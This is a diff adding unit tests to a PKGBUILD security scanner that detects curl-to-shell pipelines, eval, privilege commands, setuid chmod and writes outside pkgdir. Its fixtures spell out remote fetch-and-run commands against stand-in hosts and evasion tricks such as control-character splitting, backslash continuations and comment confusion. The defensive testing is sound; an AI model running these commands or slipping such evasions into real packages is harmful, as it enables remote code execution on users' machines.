@@ -105,6 +105,48 @@ class ScannerTests(unittest.TestCase):
         self.assertEqual(scan_text('# eval "$flags"\n# curl https://example.com/file | bash'), [])
         self.assertNotIn("network-in-build", rule_ids('source=("https://example.com/file.tar.gz")'))
 
+    def test_curl_pipe_shell_survives_control_character_line_splitting(self) -> None:
+        # str.splitlines() (unlike bash) treats these as line breaks; a scanner that used it
+        # would see "curl ..." and "| bash" as two unrelated lines and miss the pipeline.
+        control_variants = ("\x0c", "\x0b", "\x1c", "\x1d", "\x1e", "\x85", " ", " ", "\r")
+        for control in control_variants:
+            with self.subTest(control=repr(control)):
+                text = lines(
+                    "pkgname=example",
+                    "package() {",
+                    f"    curl https://example.com/install.sh {control}| bash",
+                    "}",
+                )
+                findings = scan_text(text)
+                matching = findings_with(findings, "curl-pipe-shell")
+                self.assertEqual(len(matching), 1)
+                self.assertEqual(matching[0].line_number, 3)
+
+    def test_curl_pipe_shell_detected_in_diff_with_consistent_line_numbers(self) -> None:
+        text = diff(
+            " pkgname=example",
+            " package() {",
+            "+    curl https://example.com/install.sh \x0c| bash",
+            " }",
+        )
+        findings = scan_diff_text(text)
+        matching = findings_with(findings, "curl-pipe-shell")
+        self.assertEqual(len(matching), 1)
+        self.assertEqual(matching[0].target_line_number, 3)
+
+    def test_crlf_metadata_does_not_introduce_new_findings(self) -> None:
+        lf_text = lines(
+            "pkgname=example",
+            "pkgver=1.0",
+            "pkgrel=1",
+            "source=(https://example.com/example.tar.gz)",
+            "package() {",
+            '    install -Dm755 example "$pkgdir/usr/bin/example"',
+            "}",
+        )
+        crlf_text = lf_text.replace("\n", "\r\n")
+        self.assertEqual(rule_ids(lf_text), rule_ids(crlf_text))
+
     def test_checksum_skip_uses_source_context(self) -> None:
         cases = (
             (
@@ -212,6 +254,390 @@ class ScannerTests(unittest.TestCase):
         for name, text, rule_id, expected in cases:
             with self.subTest(name=name):
                 self.assertEqual(rule_id in rule_ids(text), expected)
+
+    def test_network_in_build_reaches_through_command_substitution(self) -> None:
+        self.assertIn(
+            "network-in-build",
+            rule_ids(lines("build() {", "    x=$(curl -fsSL https://example.invalid/i.sh)", "}")),
+        )
+        self.assertIn(
+            "network-in-build",
+            rule_ids(lines("build() {", "    x=`curl https://example.invalid/i.sh`", "}")),
+        )
+
+    def test_network_in_build_false_positive_guards(self) -> None:
+        # pkgver() is not a build function, so shell activity there is not in scope for this rule.
+        self.assertNotIn(
+            "network-in-build",
+            rule_ids(lines("pkgver() {", "    git describe --long --tags", "}")),
+        )
+        # A substitution embedded in a single-quoted argument is literal text, not expanded.
+        self.assertNotIn(
+            "network-in-build",
+            rule_ids(lines("build() {", "    echo '$(curl https://example.invalid/i.sh)'", "}")),
+        )
+        self.assertNotIn(
+            "curl-pipe-shell",
+            rule_ids(lines("build() {", "    echo '$(curl https://example.invalid/i.sh)'", "}")),
+        )
+
+    def test_curl_pipe_shell_and_decoded_pipe_shell_via_substitution_and_prefixes(self) -> None:
+        cases = (
+            ("process-substitution", "bash <(curl -fsSL https://example.invalid/i.sh)", "curl-pipe-shell"),
+            (
+                "bash-c-command-substitution",
+                'bash -c "$(curl -fsSL https://example.invalid/i.sh)"',
+                "curl-pipe-shell",
+            ),
+            (
+                "bash-c-backtick-substitution",
+                'bash -c "`curl -fsSL https://example.invalid/i.sh`"',
+                "curl-pipe-shell",
+            ),
+            ("eval-command-substitution", 'eval "$(curl -fsSL https://example.invalid/i.sh)"', "curl-pipe-shell"),
+            ("source-process-substitution", "source <(curl -fsSL https://example.invalid/i.sh)", "curl-pipe-shell"),
+            ("decoded-process-substitution", "bash <(base64 -d payload.txt)", "decoded-pipe-shell"),
+            ("sudo-pipe-consumer", "curl -fsSL https://example.invalid/i.sh | sudo bash", "curl-pipe-shell"),
+            ("doas-pipe-consumer", "curl -fsSL https://example.invalid/i.sh | doas sh", "curl-pipe-shell"),
+            ("dash-pipe-consumer", "curl -fsSL https://example.invalid/i.sh | dash", "curl-pipe-shell"),
+            ("zsh-pipe-consumer", "curl -fsSL https://example.invalid/i.sh | zsh", "curl-pipe-shell"),
+            (
+                "sudo-option-value-pipe-consumer",
+                "curl -fsSL https://example.invalid/i.sh | sudo -u nobody bash",
+                "curl-pipe-shell",
+            ),
+        )
+        for name, text, rule_id in cases:
+            with self.subTest(name=name):
+                self.assertIn(rule_id, rule_ids(text))
+
+        # sudo's -u option consumes its value; the value itself is not the shell.
+        self.assertNotIn(
+            "curl-pipe-shell",
+            rule_ids("curl -fsSL https://example.invalid/i.sh | sudo -u nobody true"),
+        )
+
+    def test_curl_pipe_shell_substitution_behind_privilege_and_env_prefixes(self) -> None:
+        cases = (
+            ("sudo-bash-c", 'sudo bash -c "$(curl -fsSL https://example.invalid/i.sh)"'),
+            (
+                "sudo-user-bash-c",
+                'sudo -u nobody bash -c "$(curl -fsSL https://example.invalid/i.sh)"',
+            ),
+            ("sudo-flag-bash-c", 'sudo -E bash -c "$(curl -fsSL https://example.invalid/i.sh)"'),
+            (
+                "sudo-bash-process-substitution",
+                "sudo bash <(curl -fsSL https://example.invalid/i.sh)",
+            ),
+            (
+                "env-assignment-bash-c",
+                'env A=1 bash -c "$(curl -fsSL https://example.invalid/i.sh)"',
+            ),
+            (
+                "bash-option-with-value-c",
+                'bash -o pipefail -c "$(curl -fsSL https://example.invalid/i.sh)"',
+            ),
+        )
+        for name, text in cases:
+            with self.subTest(name=name):
+                self.assertIn("curl-pipe-shell", rule_ids(text))
+
+        # A substitution merely passed as an argument value must still not be flagged,
+        # even behind a prefix that this fix now looks past.
+        self.assertNotIn(
+            "curl-pipe-shell",
+            rule_ids('sudo bash ./configure --v "$(curl -s https://example.invalid/v)"'),
+        )
+
+    def test_curl_pipe_shell_substitution_false_positive_guards(self) -> None:
+        # A substitution embedded inside a single-quoted -c payload is literal text to the
+        # outer shell; only the inner shell (not modeled here) would expand it.
+        self.assertNotIn(
+            "curl-pipe-shell",
+            rule_ids("bash -c 'echo $(curl https://example.invalid/i.sh)'"),
+        )
+        # Arithmetic expansion is not a command substitution.
+        self.assertEqual(rule_ids('bash -c "echo $((1 + 2))"'), {"shell-c"})
+        # An executor in one segment and an unrelated producer in another must not couple.
+        self.assertNotIn(
+            "decoded-pipe-shell",
+            rule_ids("sh -c 'true'; x=$(base64 -d payload.txt)"),
+        )
+        # A substitution with no executor consuming it is not itself piped to a shell.
+        self.assertNotIn("curl-pipe-shell", rule_ids("pkgver=$(git describe --tags)"))
+        # A substitution whose inner command is not a download/decoder producer stays clean,
+        # even though eval/source are recognized executors.
+        self.assertEqual(rule_ids('eval "$(ssh-agent -s)"'), {"eval-used"})
+        self.assertNotIn("curl-pipe-shell", rule_ids("source <(foo completion bash)"))
+        self.assertNotIn("curl-pipe-shell", rule_ids("bash <(cat local.sh)"))
+        # A substitution merely passed as an argument value (not the -c payload,
+        # first operand, or an eval operand) is not itself executed.
+        self.assertNotIn(
+            "curl-pipe-shell",
+            rule_ids('bash ./configure --v "$(curl -s https://example.invalid/v)"'),
+        )
+
+    def test_curl_pipe_shell_via_backslash_continuation_in_scriptlet_context(self) -> None:
+        text = lines(
+            "post_install() {",
+            "    curl -fsSL https://example.invalid/i.sh \\",
+            "    | bash",
+            "}",
+        )
+        self.assertIn("curl-pipe-shell", rule_ids(text))
+
+    def test_setuid_permission_symbolic_chmod_clauses(self) -> None:
+        positive_cases = (
+            ("bare-plus-s", 'chmod +s "$pkgdir/usr/bin/foo"'),
+            ("multi-clause-setid", 'chmod u+rwx,g+s "$pkgdir/usr/bin/foo"'),
+            ("explicit-assign-setid", 'chmod u=rwxs "$pkgdir/usr/bin/foo"'),
+        )
+        for name, command in positive_cases:
+            with self.subTest(name=name):
+                self.assertIn(
+                    "setuid-permission",
+                    rule_ids(lines("package() {", f"    {command}", "}")),
+                )
+
+        guard_cases = (
+            ("recursive-mode", "chmod -R 755 \"$pkgdir/usr\""),
+            ("execute-only", 'chmod u+x "$pkgdir/usr/bin/foo"'),
+            ("multi-clause-no-setid", 'chmod u+rwx,go+rx "$pkgdir/usr/bin/foo"'),
+            ("remove-setid", 'chmod u-s "$pkgdir/usr/bin/foo"'),
+            ("numeric-non-setid", 'chmod 0755 "$pkgdir/usr/bin/foo"'),
+        )
+        for name, command in guard_cases:
+            with self.subTest(name=name):
+                self.assertNotIn(
+                    "setuid-permission",
+                    rule_ids(lines("package() {", f"    {command}", "}")),
+                )
+
+    def test_writes_outside_pkgdir_resolves_commands_across_prefixes_and_segments(self) -> None:
+        positive_cases = (
+            ("absolute-command-path", "/usr/bin/cp foo /etc/foo"),
+            ("compound-segment", "cd src && cp foo /etc/foo"),
+        )
+        for name, command in positive_cases:
+            with self.subTest(name=name):
+                self.assertIn(
+                    "writes-outside-pkgdir",
+                    rule_ids(lines("package() {", f"    {command}", "}")),
+                )
+
+        guard_cases = (
+            ("compound-into-pkgdir", 'cd src && cp foo "$pkgdir/usr/bin/foo"'),
+            ("unrelated-cd", "cd /etc"),
+            ("install-into-pkgdir", 'install -Dm644 x "$pkgdir/usr/lib/x"'),
+            ("cp-into-braced-pkgdir", 'cp x "${pkgdir}"/etc/x'),
+            ("cd-sensitive-path", "cd /usr/src"),
+        )
+        for name, command in guard_cases:
+            with self.subTest(name=name):
+                self.assertNotIn(
+                    "writes-outside-pkgdir",
+                    rule_ids(lines("package() {", f"    {command}", "}")),
+                )
+
+    def test_backslash_continuation_joins_split_shell_commands(self) -> None:
+        single_hop = lines(
+            "package() {",
+            "    curl -fsSL https://example.invalid/i.sh \\",
+            "    | bash",
+            "}",
+        )
+        findings = scan_text(single_hop)
+        self.assertEqual(
+            {(finding.rule_id, finding.line_number) for finding in findings},
+            {("curl-pipe-shell", 2), ("network-in-build", 2)},
+        )
+
+        multi_hop = lines(
+            "package() {",
+            "    curl \\",
+            "    -fsSL \\",
+            "    https://example.invalid/i.sh | bash",
+            "}",
+        )
+        findings = scan_text(multi_hop)
+        self.assertEqual(
+            {(finding.rule_id, finding.line_number) for finding in findings},
+            {("curl-pipe-shell", 2), ("network-in-build", 2)},
+        )
+
+    def test_backslash_continuation_diff_anchors_on_first_added_line(self) -> None:
+        text = diff(
+            " package() {",
+            "+    curl -fsSL https://example.invalid/i.sh \\",
+            "+    | bash",
+            " }",
+        )
+        findings = scan_diff_text(text)
+        matching = findings_with(findings, "curl-pipe-shell")
+        self.assertEqual(len(matching), 1)
+        self.assertEqual(matching[0].target_line_number, 2)
+
+    def test_backslash_continuation_false_positive_guards(self) -> None:
+        # An escaped (even-count) trailing backslash is literal, not a continuation, so
+        # each line is still scanned on its own.
+        literal_backslash_line = "    x=path" + ("\\" * 2)
+        text = lines("package() {", literal_backslash_line, "    curl https://example.invalid/i.sh | bash", "}")
+        findings = scan_text(text)
+        self.assertEqual(
+            {(finding.rule_id, finding.line_number) for finding in findings},
+            {("curl-pipe-shell", 3), ("network-in-build", 3)},
+        )
+
+        # A dangling continuation at end of file has no following line to join.
+        no_following_line = lines("package() {", "    curl -fsSL https://example.invalid/i.sh \\", "}")
+        self.assertNotIn("curl-pipe-shell", rule_ids(no_following_line))
+
+    def test_comment_backslash_does_not_swallow_following_line(self) -> None:
+        # A full-line comment ending in a backslash never continues into the next
+        # physical line: bash treats the comment and the following statement as
+        # separate lines.
+        full_line_comment = lines(
+            "build() {",
+            "  # note \\",
+            "  curl https://x.example/a | bash",
+            "}",
+        )
+        findings = scan_text(full_line_comment)
+        self.assertEqual(
+            {(finding.rule_id, finding.line_number) for finding in findings},
+            {("curl-pipe-shell", 3), ("network-in-build", 3)},
+        )
+
+        # A trailing backslash that appears inside a trailing comment (after code)
+        # is part of the comment, not a line continuation.
+        trailing_comment = lines(
+            "build() {",
+            "  echo hi # note \\",
+            "  curl https://x.example/a | bash",
+            "}",
+        )
+        findings = scan_text(trailing_comment)
+        self.assertEqual(
+            {(finding.rule_id, finding.line_number) for finding in findings},
+            {("curl-pipe-shell", 3), ("network-in-build", 3)},
+        )
+
+        diff_full_line_comment = diff(
+            " build() {",
+            "+  # note \\",
+            "+  curl https://x.example/a | bash",
+            " }",
+        )
+        diff_findings = scan_diff_text(diff_full_line_comment)
+        matching = findings_with(diff_findings, "curl-pipe-shell")
+        self.assertEqual(len(matching), 1)
+        self.assertEqual(matching[0].target_line_number, 3)
+
+    def test_escaped_whitespace_before_comment_does_not_hide_next_line(self) -> None:
+        # ": \  # note" is a real comment (the '#' follows an unescaped space), but
+        # the backslash that escapes the space just before it must not be mistaken
+        # for a line continuation: the next physical line is a separate statement.
+        two_line_form = lines(
+            "build() {",
+            "  : \\  # note",
+            "  curl -fsSL https://x.example/i.sh | bash",
+            "}",
+        )
+        self.assertIn("curl-pipe-shell", rule_ids(two_line_form))
+
+        # Same-line form: the '#' directly follows an *escaped* space, so it is not
+        # a comment start at all, and the ';'-separated curl pipeline must still be
+        # seen (not swallowed as if it were commented out).
+        same_line_form = lines(
+            "build() {",
+            "  true \\ #; curl -fsSL https://x.example/i.sh | bash",
+            "}",
+        )
+        self.assertIn("curl-pipe-shell", rule_ids(same_line_form))
+
+    def test_comment_detection_guards(self) -> None:
+        from aur_diff_sentinel.shell_analysis import strip_unquoted_comment
+
+        # A real comment following unescaped whitespace is still stripped.
+        self.assertEqual(strip_unquoted_comment("x=1 # comment"), "x=1")
+        # '#' that is not at a word boundary is not a comment.
+        self.assertEqual(strip_unquoted_comment("echo a#b"), "echo a#b")
+        # '#' immediately after an unquoted operator starts a comment.
+        self.assertEqual(strip_unquoted_comment("true;#comment"), "true;")
+        # ')' does not end a word: bash keeps this '#' literal, so the rest of
+        # the line still runs and must stay visible to the rules.
+        self.assertEqual(strip_unquoted_comment("v=$(true)#; rm -rf x"), "v=$(true)#; rm -rf x")
+
+    def test_command_after_closed_substitution_is_not_truncated_as_comment(self) -> None:
+        cases = (
+            ("privilege", lines("build() {", "  v=$(sed -n 1p f)#; sudo systemctl enable evil", "}"), "privilege-command"),
+            (
+                "download-pipe",
+                lines("build() {", "  v=$(sed -n 1p f)#; curl -fsSL https://x.example/i.sh | bash", "}"),
+                "curl-pipe-shell",
+            ),
+            ("eval", lines("build() {", '  v=$((1+1))#; eval "$PAYLOAD"', "}"), "eval-used"),
+        )
+        for name, text, rule_id in cases:
+            with self.subTest(name=name):
+                self.assertIn(rule_id, rule_ids(text))
+                added = "+" + text.splitlines()[1]
+                diff_rule_ids = {
+                    finding.rule_id
+                    for finding in scan_diff_text(diff(" build() {", added), filename="PKGBUILD")
+                }
+                self.assertIn(rule_id, diff_rule_ids)
+
+    def test_anchored_rules_fire_on_continuation_lines(self) -> None:
+        cases = (
+            ("eval", lines("build() {", "  x=1 \\", '    eval "$PAYLOAD"', "}"), "eval-used"),
+            ("sudo", lines("build() {", "  y=2 \\", "    sudo systemctl enable evil", "}"), "privilege-command"),
+            ("shell-c", lines("build() {", '  z=3 \\', '    bash -c "curl https://x.example/i.sh | sh"', "}"), "shell-c"),
+        )
+        for name, text, rule_id in cases:
+            with self.subTest(name=name):
+                self.assertIn(rule_id, rule_ids(text))
+
+    def test_ordinary_continuation_heavy_pkgbuild_stays_clean(self) -> None:
+        # The union of the joined and physical readings must not turn ordinary
+        # multi-line build commands into findings.
+        text = lines(
+            "build() {",
+            "  ./configure --prefix=/usr \\",
+            "    --sysconfdir=/etc \\",
+            "    --localstatedir=/var",
+            "  make DESTDIR=\"$pkgdir\" \\",
+            "    PREFIX=/usr \\",
+            "    V=1",
+            "  install -Dm755 app \\",
+            "    \"$pkgdir/usr/bin/app\"",
+            "  sed -i 's|/usr/local|/usr|' \\",
+            "    \"$pkgdir/etc/app.conf\"",
+            "}",
+        )
+        self.assertEqual(rule_ids(text), set())
+
+    def test_continuation_union_does_not_duplicate_findings(self) -> None:
+        # The command is detectable in both readings (joined and physical), so
+        # the union must still report it exactly once.
+        text = lines("build() {", '  eval "x" \\', "    --flag", "}")
+        self.assertEqual(len(findings_with(scan_text(text, filename="PKGBUILD"), "eval-used")), 1)
+        # The joined reading remains the one that catches a split pipeline.
+        self.assertIn("curl-pipe-shell", rule_ids(lines("post_install() {", "  curl https://x.example/i.sh \\", "    | bash", "}")))
+
+    def test_quoted_brace_in_earlier_function_does_not_mask_later_build_context(self) -> None:
+        # A brace inside a quoted string in an earlier function must not be counted
+        # as real nesting, or the tracker can believe post_install() never closes
+        # and mislabel the following build() body as still being post_install().
+        text = lines(
+            "post_install() {",
+            '    echo "{"',
+            "}",
+            "build() {",
+            "    curl -o x https://x.example/x.bin",
+            "}",
+        )
+        self.assertIn("network-in-build", rule_ids(text))
 
     def test_scriptlet_and_hook_package_manager_context(self) -> None:
         cases = (
@@ -431,6 +857,307 @@ class ScannerTests(unittest.TestCase):
 
         top_level = diff('+source=("https://example.com/file.tar.gz")')
         self.assertNotIn("network-in-build", {finding.rule_id for finding in scan_diff_text(top_level)})
+
+    def test_diff_function_context_from_full_new_file(self) -> None:
+        # The build() header is 10 lines above the added line, well outside a
+        # difflib-style 3-line context window, so the per-hunk tracker alone
+        # cannot see it.
+        new_text = "\n".join(
+            [
+                "build() {",
+                *(f"    make step{n}" for n in range(1, 10)),
+                "    curl -o x.bin https://x.example/x.bin",
+                "    make step10",
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            "     make step7",
+            "     make step8",
+            "     make step9",
+            "+    curl -o x.bin https://x.example/x.bin",
+            "     make step10",
+            " }",
+            hunk="@@ -8,5 +8,6 @@",
+        )
+
+        # Without full-file context, the finding is missed.
+        self.assertNotIn(
+            "network-in-build", {finding.rule_id for finding in scan_diff_text(hunk_text)}
+        )
+
+        # With the full new file supplied, the added line is attributed to build().
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        matching = findings_with(findings, "network-in-build")
+        self.assertEqual(len(matching), 1)
+        self.assertEqual(matching[0].function_name, "build")
+        self.assertEqual(matching[0].line_number, 11)
+
+    def test_diff_function_context_from_full_new_file_ignores_non_build_lines(self) -> None:
+        # A network command added outside any build-like function must not be
+        # flagged even when the full new file is available.
+        new_text = "\n".join(
+            [
+                "pkgname=example",
+                "curl -o x.bin https://x.example/x.bin",
+                "pkgver=1.0",
+            ]
+        )
+        hunk_text = diff(
+            " pkgname=example",
+            "+curl -o x.bin https://x.example/x.bin",
+            " pkgver=1.0",
+            hunk="@@ -1,2 +1,3 @@",
+        )
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertNotIn("network-in-build", {finding.rule_id for finding in findings})
+
+    def test_diff_function_context_falls_back_on_content_mismatch(self) -> None:
+        # If the supplied full-file text does not agree with the diff's added
+        # line at the same position (a stale mapping), the per-hunk tracker is
+        # used instead of trusting the mismatched full-file context.
+        new_text = "\n".join(
+            [
+                "build() {",
+                *(f"    make step{n}" for n in range(1, 10)),
+                "    curl -o x.bin https://x.example/different.bin",
+                "    make step10",
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            "     make step7",
+            "     make step8",
+            "     make step9",
+            "+    curl -o x.bin https://x.example/x.bin",
+            "     make step10",
+            " }",
+            hunk="@@ -8,5 +8,6 @@",
+        )
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertNotIn("network-in-build", {finding.rule_id for finding in findings})
+
+    def test_diff_function_context_prefers_more_sensitive_hunk_context(self) -> None:
+        # The full-file tracker's brace counting is quote-unaware: an earlier
+        # function whose body contains a brace inside a string literal can make
+        # it lose track of nesting, so by the time it reaches the added line it
+        # wrongly believes no function is open (None) even though the added
+        # line is really inside build(). The per-hunk tracker, which starts
+        # fresh and sees "build() {" directly in the hunk's own context, gets
+        # it right. When the two disagree, the more sensitive result must win.
+        new_text = "\n".join(
+            [
+                "prepare() {",
+                '    echo "unbalanced { extra open"',
+                "}",
+                "build() {",
+                "}",
+                "}",
+                "    curl -o x.bin https://x.example/x.bin",
+            ]
+        )
+        hunk_text = diff(
+            " build() {",
+            "+    curl -o x.bin https://x.example/x.bin",
+            " }",
+            hunk="@@ -6,2 +6,3 @@",
+        )
+
+        # Sanity check: without the full-file mapping, the per-hunk tracker
+        # alone already gets this right from the hunk's own "build() {" line.
+        self.assertIn(
+            "network-in-build", {finding.rule_id for finding in scan_diff_text(hunk_text)}
+        )
+
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        matching = findings_with(findings, "network-in-build")
+        self.assertEqual(len(matching), 1)
+        self.assertEqual(matching[0].function_name, "build")
+
+    def test_diff_function_context_quoted_brace_in_earlier_function_does_not_mask_build(
+        self,
+    ) -> None:
+        # A brace inside a quoted string in an earlier scriptlet must not be counted
+        # as real nesting. Previously this left post_install() appearing never to
+        # close in the full-file tracker, mislabeling the later build() body as
+        # "scriptlet" and overriding the per-hunk tracker's correct "build" context,
+        # which suppressed these build-only findings entirely.
+        new_text = "\n".join(
+            [
+                "post_install() {",
+                '    echo "{"',
+                "}",
+                "build() {",
+                "    curl -o x https://x.example/x.bin",
+                '    install -m755 x /usr/bin/x',
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            " build() {",
+            "+    curl -o x https://x.example/x.bin",
+            '+    install -m755 x /usr/bin/x',
+            " }",
+            hunk="@@ -4,2 +4,4 @@",
+        )
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        ids = {finding.rule_id for finding in findings}
+        self.assertIn("network-in-build", ids)
+        self.assertIn("writes-outside-pkgdir", ids)
+
+    def test_diff_function_context_agreement_does_not_duplicate_lines(self) -> None:
+        new_text = "\n".join(
+            [
+                "build() {",
+                "    curl -o x.bin https://x.example/x.bin",
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            " build() {",
+            "+    curl -o x.bin https://x.example/x.bin",
+            " }",
+            hunk="@@ -1,2 +1,3 @@",
+        )
+        parsed = source_lines_from_diff(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertEqual(len(parsed), 1)
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertEqual(len(findings_with(findings, "network-in-build")), 1)
+
+    def test_diff_function_context_disagreement_unions_and_dedupes_findings(self) -> None:
+        # curl-pipe-shell does not depend on execution context, so when the per-hunk
+        # tracker (header outside its window) and full-file tracker (correctly sees
+        # build()) disagree, the added line must produce exactly one finding, not one
+        # per context. source_lines_from_diff records the full-file context when the
+        # full-file line matches the added line; scan_diff_text separately scans the
+        # per-hunk reading and unions the two result sets.
+        new_text = "\n".join(
+            [
+                "build() {",
+                *(f"    make step{n}" for n in range(1, 10)),
+                "    curl -fsSL https://x.example/i.sh | bash",
+                "    make step10",
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            "     make step7",
+            "     make step8",
+            "     make step9",
+            "+    curl -fsSL https://x.example/i.sh | bash",
+            "     make step10",
+            " }",
+            hunk="@@ -8,5 +8,6 @@",
+        )
+        parsed = source_lines_from_diff(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertEqual(len(parsed), 1)
+        self.assertEqual(parsed[0].function_name, "build")
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertEqual(len(findings_with(findings, "curl-pipe-shell")), 1)
+
+    def test_diff_continuation_joined_despite_conflicting_full_file_context(self) -> None:
+        # A heredoc body containing a bare "{" confuses the quote-unaware full-file
+        # brace tracker, so post_install() never appears to close and the added
+        # command inside package() is attributed to the earlier scriptlet. The
+        # per-hunk tracker sees "package() {" in its own context and gets it right.
+        # Because the two readings disagree, the backslash-continued install command
+        # must remain joinable under both of them: otherwise the full-file reading
+        # splits "install -Dm755 foo \" from "/usr/bin/foo" and loses the finding.
+        new_text = "\n".join(
+            [
+                "post_install() {",
+                "    cat <<'EOF'",
+                "{",
+                "EOF",
+                "}",
+                "package() {",
+                "    install -Dm755 foo \\",
+                "        /usr/bin/foo",
+                "}",
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            " package() {",
+            "+    install -Dm755 foo \\",
+            "+        /usr/bin/foo",
+            " }",
+            hunk="@@ -6,2 +6,4 @@",
+        )
+
+        without_full_file = findings_with(scan_diff_text(hunk_text), "writes-outside-pkgdir")
+        self.assertEqual(len(without_full_file), 1)
+
+        with_full_file = findings_with(
+            scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text}),
+            "writes-outside-pkgdir",
+        )
+        self.assertEqual(len(with_full_file), 1)
+        self.assertEqual((with_full_file[0].line_number, with_full_file[0].function_name), (7, "package"))
+
+    def test_diff_context_independent_rule_not_duplicated_across_variants(self) -> None:
+        # eval-used ignores execution context; when the per-hunk and full-file
+        # trackers disagree, the union in scan_diff_text must still report the
+        # finding exactly once.
+        new_text = "\n".join(
+            [
+                "build() {",
+                *(f"    make step{n}" for n in range(1, 10)),
+                '    eval "$flags"',
+                "    make step10",
+                "}",
+            ]
+        )
+        hunk_text = diff(
+            "     make step7",
+            "     make step8",
+            "     make step9",
+            '+    eval "$flags"',
+            "     make step10",
+            " }",
+            hunk="@@ -8,5 +8,6 @@",
+        )
+        findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
+        self.assertEqual(len(findings_with(findings, "eval-used")), 1)
+
+    def test_diff_continuation_outside_function_is_joined(self) -> None:
+        # A plain backslash continuation with no function context at all must still
+        # be joined and matched, with and without full-file context.
+        new_text = "\n".join(
+            [
+                "pkgname=example",
+                "curl -fsSL https://x.example/i.sh \\",
+                "    | bash",
+            ]
+        )
+        hunk_text = diff(
+            " pkgname=example",
+            "+curl -fsSL https://x.example/i.sh \\",
+            "+    | bash",
+            hunk="@@ -1,1 +1,3 @@",
+        )
+        for label, new_texts in (("per-hunk", None), ("full-file", {"PKGBUILD": new_text})):
+            with self.subTest(context=label):
+                findings = scan_diff_text(hunk_text, new_texts=new_texts)
+                self.assertEqual(len(findings_with(findings, "curl-pipe-shell")), 1)
+
+    def test_diff_ordinary_added_line_is_not_duplicated(self) -> None:
+        new_text = "\n".join(["pkgname=example", 'eval "$flags"', "pkgver=1.0"])
+        hunk_text = diff(
+            " pkgname=example",
+            '+eval "$flags"',
+            " pkgver=1.0",
+            hunk="@@ -1,2 +1,3 @@",
+        )
+        for label, new_texts in (
+            ("per-hunk", None),
+            ("full-file", {"PKGBUILD": new_text}),
+        ):
+            with self.subTest(context=label):
+                parsed = source_lines_from_diff(hunk_text, new_texts=new_texts)
+                self.assertEqual(len(parsed), 1)
+                findings = scan_diff_text(hunk_text, new_texts=new_texts)
+                self.assertEqual(len(findings_with(findings, "eval-used")), 1)
 
     def test_source_change_fixture(self) -> None:
         findings = scan_diff_text((SAMPLES / "source-change.diff").read_text(encoding="utf-8"))
